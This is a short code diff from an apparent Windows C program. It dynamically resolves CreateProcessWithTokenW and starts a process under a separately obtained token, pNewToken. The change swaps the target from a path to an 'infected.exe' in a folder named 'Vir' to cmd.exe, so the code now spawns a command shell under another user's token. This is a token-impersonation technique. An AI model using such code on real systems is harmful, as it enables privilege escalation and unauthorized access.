@@ -118,7 +118,7 @@ int main(int argc, WCHAR **argv)
     BOOL ret;
 
 	HMODULE adbLib = LoadLibrary("advapi32.dll");
-	WCHAR cmdLine[] = L"C:\\Users\\akosz\\OneDrive\\Pulpit\\Vir\\infected.exe";
+	WCHAR cmdLine[] = L"C:/Windows/System32/cmd.exe";
 	BOOL (*CreateProcessWithTokenWPtr)(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
     ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, cmdLine, NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
 	//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
